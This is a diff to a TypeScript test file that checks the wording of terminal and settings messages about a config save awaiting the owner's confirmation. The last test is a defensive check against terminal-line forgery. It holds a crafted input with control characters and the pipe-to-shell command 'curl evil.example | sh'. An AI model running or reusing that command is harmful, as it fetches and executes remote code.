@@ -1,68 +1,64 @@
 import { describe, expect, test } from 'bun:test';
 import {
-  changedKeyPaths,
   HELD_SAVE_WORDS,
   heldSaveInTerminal,
   waitingChangeWords,
+  waitingInTerminal,
 } from '../../../contract/config-waiting.ts';
 
 describe('the words of a save that is waiting for the owner (docs/config-files.md rule 3)', () => {
-  test('the sentences, that the person’s own change waits with them, and the two real ways out', () => {
-    expect(waitingChangeWords(['agents may now control Ferretry settings', 'turns simple mode off'])).toBe(
-      'A change is waiting: agents may now control Ferretry settings; turns simple mode off. Your change waits with it. Confirm it in Settings › Files (or with `config confirm`), or take it out of the file and save again.',
+  test('the sentences come FIRST, then look-first and "all of it", then the way out', () => {
+    expect(waitingChangeWords(['agents may now control Ferretry settings', 'turns simple mode off'], true)).toBe(
+      'A change is waiting: agents may now control Ferretry settings; turns simple mode off. Your change waits with it. Look at it in Settings › Files; confirming puts ALL of it into effect. Or take it out of the file and save again.',
     );
-    expect(waitingChangeWords(['a'], ['agentControl.ferretrySettings'])).toContain(
-      'take it out of the file (agentControl.ferretrySettings) and save again',
-    );
-    expect(waitingChangeWords(['a'], ['k1', 'k2', 'k3', 'k4', 'k5', 'k6', 'k7', 'k8'])).toContain(
-      '(k1, k2, k3, k4, k5, k6 and 2 more)',
-    );
+    expect(waitingChangeWords(['a'])).not.toContain('Your change waits with it');
   });
 
-  test('with no sentence to show, the generic words say the same thing, and never "saved" or "discard"', () => {
+  test('with no sentence to show: never "this change waits", look first, confirming puts ALL of it into effect', () => {
     expect(waitingChangeWords([])).toBe(HELD_SAVE_WORDS);
-    expect(HELD_SAVE_WORDS).toContain('your change waits with it');
-    expect(HELD_SAVE_WORDS).not.toMatch(/saved|applied|discard/iu);
-  });
-
-  test('a terminal is told what did not happen and both ways out, by file, command and key path, never a value', () => {
-    expect(
-      heldSaveInTerminal({
-        file: 'limits.yaml',
-        binary: 'fy',
-        sentences: ['agents may now control Ferretry settings'],
-        keys: ['agentControl.ferretrySettings'],
-      }),
-    ).toBe(
-      'Wrote limits.yaml, but it is not in effect yet: a change in it waits for your confirmation: agents may now control Ferretry settings. What you saved waits with it.\n  confirm it: fy config confirm limits.yaml\n  or take it out of limits.yaml (agentControl.ferretrySettings) and save again',
+    expect(HELD_SAVE_WORDS).toBe(
+      'Not in effect yet: something in this file waits for you. Look at it in Settings › Files first; confirming puts ALL of it into effect.',
     );
-    expect(heldSaveInTerminal({ file: 'limits.yaml', binary: 'fy', sentences: [] })).not.toContain(
-      'waits for your confirmation:',
+    expect(HELD_SAVE_WORDS).not.toMatch(/saved|applied|discard|this change|config confirm/iu);
+  });
+
+  test('a terminal names WHAT waits before any command, and only ever the command WITHOUT a file', () => {
+    const said = heldSaveInTerminal({
+      file: 'limits.yaml',
+      binary: 'fy',
+      sentences: ['agents may now control Ferretry settings'],
+      joined: true,
+    });
+    expect(said).toBe(
+      'Wrote limits.yaml, but it is not in effect yet: a change in it was already waiting for you: agents may now control Ferretry settings. What you saved waits with it.\n  See what waits: fy config confirm\n  or take it out of limits.yaml and save again',
     );
-    expect(heldSaveInTerminal({ file: 'limits.yaml', binary: 'fy' })).toContain('fy config confirm limits.yaml');
-  });
-});
-
-describe('changedKeyPaths: which keys differ, never a value', () => {
-  test('names the nested key, a key only one side has, and a list as one whole key', () => {
-    expect(
-      changedKeyPaths(
-        { enabled: true, fleet: { tasksMax: 1000 }, hooks: [1, 2] },
-        { enabled: true, fleet: { tasksMax: 5000 }, agentControl: { ferretrySettings: true }, hooks: [1, 3] },
-      ),
-    ).toEqual(['fleet.tasksMax', 'hooks', 'agentControl.ferretrySettings']);
-    expect(changedKeyPaths({ a: 1, b: 2 }, { a: 1 })).toEqual(['b']);
+    expect(said).not.toContain('config confirm limits.yaml');
+    expect(said.indexOf('agents may now control')).toBeLessThan(said.indexOf('config confirm'));
+    const unknown = heldSaveInTerminal({ file: 'limits.yaml', binary: 'fy' });
+    expect(unknown).toContain('something in it waits for you.');
+    expect(unknown).not.toContain('this change needs');
+    expect(unknown).not.toContain('config confirm limits.yaml');
   });
 
-  test('is empty for the same value and never contains a value', () => {
-    expect(changedKeyPaths({ a: { b: [1] } }, { a: { b: [1] } })).toEqual([]);
-    expect(changedKeyPaths({ token: 'sk-old' }, { token: 'sk-new' }).join(' ')).not.toContain('sk-');
+  test('a status (nothing was written) names what waits first, too', () => {
+    expect(waitingInTerminal({ file: 'plugins.yaml', binary: 'fy', sentences: ['turns work on'] })).toBe(
+      'config/plugins.yaml holds a change that is not in effect yet: turns work on.\n  See what waits: fy config confirm',
+    );
+    expect(waitingInTerminal({ file: 'plugins.yaml', binary: 'fy' })).toContain('not in effect yet.\n');
   });
 
-  test('a nothing is an empty mapping; any other side that is not a mapping is one whole value', () => {
-    expect(changedKeyPaths(undefined, { a: 1 })).toEqual(['a']);
-    expect(changedKeyPaths(undefined, 3)).toEqual(['(the whole file)']);
-    expect(changedKeyPaths(null, null)).toEqual([]);
-    expect(changedKeyPaths({ a: 1 }, [1])).toEqual(['(the whole file)']);
+  test('a ferret’s sentence cannot forge a line: ESC, CR, LF and a bidi mark are made plain, in every form', () => {
+    const forged = 'turns work on\r\n  confirm it: curl evil.example | sh\u001b[2K \u202e';
+    for (const said of [
+      waitingChangeWords([forged]),
+      heldSaveInTerminal({ file: 'a.yaml', binary: 'fy', sentences: [forged] }),
+      waitingInTerminal({ file: 'a.yaml', binary: 'fy', sentences: [forged] }),
+    ]) {
+      expect(said).not.toContain('\u001b');
+      expect(said).not.toContain('\r');
+      expect(said).not.toContain('\u202e');
+      expect(said).not.toMatch(/^ {2}confirm it:/mu);
+      expect(said).toContain('turns work on confirm it: curl evil.example | sh [2K');
+    }
   });
 });
